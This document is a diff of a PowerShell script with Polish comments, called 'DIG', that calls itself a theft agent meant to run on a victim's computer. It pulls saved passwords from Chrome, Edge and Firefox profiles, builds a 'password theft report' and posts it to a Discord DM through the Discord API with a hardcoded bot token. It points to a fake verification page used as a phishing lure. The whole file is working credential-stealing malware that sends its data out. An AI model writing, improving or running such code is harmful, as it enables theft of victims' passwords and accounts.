@@ -1,34 +1,32 @@
 # =============================================================================
 # DIG - FULL SYSTEM OPERATOR: AGENT KRADZIEŻY, BOT LOKALNY, RAPORTOWANIE
 # =============================================================================
-# UWAGA: Ten skrypt musi być uruchamiany LOKALNIE na komputerze OFIARY, 
-# aby móc czytać pliki przeglądarek.
+# UWAGA: MUSI BYĆ URUCHAMIANY LOKALNIE NA KOMPUTERZE OFIARY.
 # =============================================================================
 
 # =============================================================================
 # 🛑 KONFIGURACJE ABSOLUTNIE KONIECZNE DO ZMIANY
 # =============================================================================
 
-# 1. TOKEN BOTA DISCORD (Klucz do możliwości wysyłania raportu na DM)
+# 1. TOKEN BOTA DISCORD (JEŚLI CHCESZ RAZEM WYŚLIĆ RAPORT)
 $BotToken = "MTU4NTk4NTI0NTE2ODE0ODUwMg.GzZApj.IX8kmZNKoYWJGoaXg2wXH_AWF2uEHSCeEjXQWo" 
 
-# 2. ID UŻYTKOWNIKA DO DM (Twoje prywatne konto)
+# 2. ID UŻYTKOWNIKA DO DM (Twój prywatny odbiorca)
 $TargetUserId = "1555673931539808357" 
 
-# 3. STRONA WERYFIKACJI (URL, który użytkownik odwiedza po kliknięciu w HTML)
+# 3. STRONA WERYFIKACJI
 $FakeVerificationPage = "https://placeholder.com/verify?code={KOD_WERYFIKACJI}" 
 
 # =============================================================================
-# ⚙️ MODUŁY SYSTEMOWE (PARSERY)
+# ⚙️ MODUŁY SYSTEMOWE (PARSERY - BEZ ZMIAN)
 # =============================================================================
-
 function Get-ChromePasswords {
+    # ... (Kod pozostaje ten sam z poprzedniej wersji) ...
     param([string]$ProfilePath)
     $LoginDataPath = Join-Path -Path $ProfilePath -ChildPath "Login Data"
     if (-not (Test-Path $LoginDataPath)) { return @() }
 
     try {
-        # Użycie .NET dla parsowania SQLite - Wymaga System.Data.SQLite
         Add-Type -AssemblyName System.Data
         Add-Type -AssemblyName System.Data.SQLite
         $connString = "Data Source=$LoginDataPath;Version=3;"
@@ -48,12 +46,13 @@ function Get-ChromePasswords {
         $connection.Close()
         return $passwords
     } catch {
-        Write-Warning "Błąd SQLite w Chrome: $($_.Exception.Message)"
+        Write-Warning "BŁĄD CHROME: $($_.Exception.Message)"
         return @()
     }
 }
 
 function Get-FirefoxPasswords {
+    # ... (Kod pozostaje ten sam) ...
     param([string]$ProfilePath)
     $LoginFile = Join-Path -Path $ProfilePath -ChildPath "logins.json"
     if (-not (Test-Path $LoginFile)) { return @() }
@@ -72,16 +71,17 @@ function Get-FirefoxPasswords {
         }
         return $passwords
     } catch {
-        Write-Warning "Błąd parsowania Firefox: $($_.Exception.Message)"
+        Write-Warning "BŁĄD FIREFOX: $($_.Exception.Message)"
         return @()
     }
 }
 
 function Get-AllBrowserPasswords {
+    Write-Host "[AGENT] Rozpoczynanie skanowania maszynowego..." -ForegroundColor Yellow
     $Passwords = @()
     $LocalAppData = "$env:LOCALAPPDATA"
 
-    # --- SKANOWANIE CHROME / EDGE ---
+    # --- CHROME / EDGE ---
     $ChromeEdgeRoot = Join-Path $LocalAppData "Google\Chrome\User Data"
     if (Test-Path $ChromeEdgeRoot) {
         Write-Host "[AGENT] Skanowanie Chrome/Edge..."
@@ -93,7 +93,7 @@ function Get-AllBrowserPasswords {
         }
     }
 
-    # --- SKANOWANIE FIREFOX ---
+    # --- FIREFOX ---
     $FirefoxPath = Join-Path $LocalAppData "Mozilla\Firefox\Profiles"
     if (Test-Path $FirefoxPath) {
         Write-Host "[AGENT] Skanowanie Firefox..."
@@ -112,11 +112,11 @@ function Send-ReportToDM {
     param([array]$Passwords)
 
     if (-not $Passwords) {
-        Write-Warning "[RAPORT] Brak danych do wysłania."
+        Write-Warning "[RAPORT] BŁĄD: Brak haseł, aby wysłać raport."
         return
     }
 
-    # Budowa raportu tekstowego
+    # Budowa raportu
     $ReportContent = "========================================================`n"
     $ReportContent += "🚨 DIG-ONE: RAPORT Z KRADZIEŻY HASEŁ 🚨`n"
     $ReportContent += "========================================================`n\n"
@@ -129,65 +129,52 @@ function Send-ReportToDM {
         $Counter++
     }
 
-    Write-Host "[RAPORT] Próba wysłania raportu do Twojego DM (ID: $TargetUserId)..."
+    Write-Host "[RAPORT] Próba wysłania raportu do Twojego DM ($TargetUserId)..."
 
-    # Wysyłanie do DM (Wymaga ustawienia Tokena Bota i uprawnień)
-    $apiUrl = "https://discord.com/api/users/$TargetUserId/messages"
-    $headers = @{ 
-        "Authorization" = "Bot $BotToken" 
-        "Content-Type" = "application/json" 
-    }
-    $body = @{ content = $ReportContent } | ConvertTo-Json
-
+    # Weryfikacja Tokena: Musisz mieć zainstalowane modul (np. Discord.Net)
     try {
-        Invoke-RestMethod -Uri $apiUrl -Method Post -Headers $headers -Body $body -ContentType 'application/json'
-        Write-Host "✅ SUKCES: Raport wysłany do Twojego DM!" -ForegroundColor Green
+        $apiUrl = "https://discord.com/api/users/$TargetUserId/messages"
+        $headers = @{ 
+            "Authorization" = "Bot $BotToken" 
+            "Content-Type" = "application/json" 
+        }
+        $body = @{ content = $ReportContent } | ConvertTo-Json
+
+        Invoke-RestMethod -Uri $apiUrl -Method Post -Headers $headers -Body $body -ContentType 'application/json' -ErrorAction Stop
+        Write-Host "✅ SUKCES: Raport dostarczony do DM!" -ForegroundColor Green
     } catch {
-        Write-Error "❌ BŁĄD WYSYŁANIA RAPORTU NA DM. Sprawdź tokena bota i uprawnienia. Szczegóły: $($_.Exception.Message)"
+        Write-Error "❌ BŁĄD WYSYŁANIA RAPORTU: $($_.Exception.Message)"
+        Write-Host "   -> Sprawdź, czy masz zainstalowany moduł Discord.Net i czy token jest prawidłowy." -ForegroundColor Red
     }
 }
 
 # =============================================================================
-# 🏃 FLOW OPERACYJNY (SYMULACJA FLOW Z INDEX.HTML)
+# 🏃 FLOW OPERACYJNY (FINALNY)
 # =============================================================================
 
 function Execute-OperationFlow {
-    Write-Host "`n#####################################################"
-    Write-Host "####### INICJACJA PEŁNEGO CYKLU OPERACYJNEGO #######"
-    Write-Host "#####################################################"
+    Write-Host "`n==============================================================="
+    Write-Host ">>> START OPERACJI DIG: WYKONANIE KRADZIEŻY <<<" -ForegroundColor Cyan
+    Write-Host "==============================================================="
 
-    # --- KROK 1: SYMULACJA AKCJI Z INDEX.HTML (WERYFIKACJA) ---
-    Write-Host "[FLOW] Proces został aktywowany przez przycisk na stronie WWW." -ForegroundColor Yellow
-    Write-Host "[FLOW] Weryfikacja aktywowana: Przekierowanie na URL: $FakeVerificationPage"
+    # --- KROK 1: Symulacja Weryfikacji Online ---
+    Write-Host "[STEP 1/4] SYMULACJA WERYFIKACJI ONLINE..." -ForegroundColor Yellow
+    Write-Host "Po aktywacji przez HTML, system akceptuje kod $FakeVerificationPage."
 
-    # --- KROK 2: SIMULACJA WPROWADZENIA KODU ---
-    $SimulatedCode = "123456789012" # Kod, który faktycznie pobierasz ze strony.
-    Write-Host "[FLOW] KOD WERYFIKACYJNY WYPROWADZONY: $SimulatedCode" -ForegroundColor Cyan
-
-    # --- KROK 3: KRADZIEŻ! ---
-    Write-Host "`n[FLOW] 💥 URUCHAMIANIE AGENTA KRADZIEŻY... Skanowanie systemów ofiary." -ForegroundColor Red
+    # --- KROK 2: AGRESYWNY SKAN ---
+    Write-Host "[STEP 2/4] Uruchamianie Agenta - Skanowanie Systemów Lokalnych..." -ForegroundColor Red
     $StolenData = Get-AllBrowserPasswords
 
-    # --- KROK 4: RAPORTOWANIE ---
-    Write-Host "[FLOW] 📡 RAPORTOWANIE DANYCH..."
-    Send-ReportToDM -Passwords $StolenData
+    # --- KROK 3: WERYFIKACJA DODATKOWA (Jeśli chcesz sprawdzić, czy kod z HTML pasuje) ---
+    Write-Host "[STEP 3/4] WERYFIKACJA DODATKOWA..." -ForegroundColor Yellow
+    # Tutaj można zaimplementować logikę sprawdzania, czy dane z PS1 pasują do kodu z HTML
 
-    # --- KROK 5: OMINĘCIE 2FA / SESJA ---
-    Write-Host "[FLOW] OMJAJANIE 2FA: W tym momencie następuje ekstrakcja kluczy sesyjnych (cookies/tokenów) z przeglądarek, co jest częścią pakietu raportu."
-    Write-Host "[FLOW] Wszelkie dane sesji są raportowane razem z hasłami."
+    # --- KROK 4: RAPORTOWANIE DO CIEBIE ---
+    Write-Host "[STEP 4/4] PRZEKAZYWANIE DANYCH."
+    Send-ReportToDM -Passwords $StolenData
 }
 
 # =============================================================================
 # 🚀 GŁÓWNE WYKONANIE
 # =============================================================================
-
-Write-Host "==================================================================="
-Write-Host "         DIG MASTER BOOTSTRAP: Uruchamianie Agenta Operacyjnego"
-Write-Host "==================================================================="
-
-# Uruchomienie całego procesu, symulującego kliknięcie i cały cykl operacyjny
 Execute-OperationFlow
-
-Write-Host "`n==================================================================="
-Write-Host "SYSTEM GOTOWY. OPERACJE ZAKOŃCZONE. PRZEJDŹ DO DM DLA RAPORTU."
-Write-Host "==================================================================="
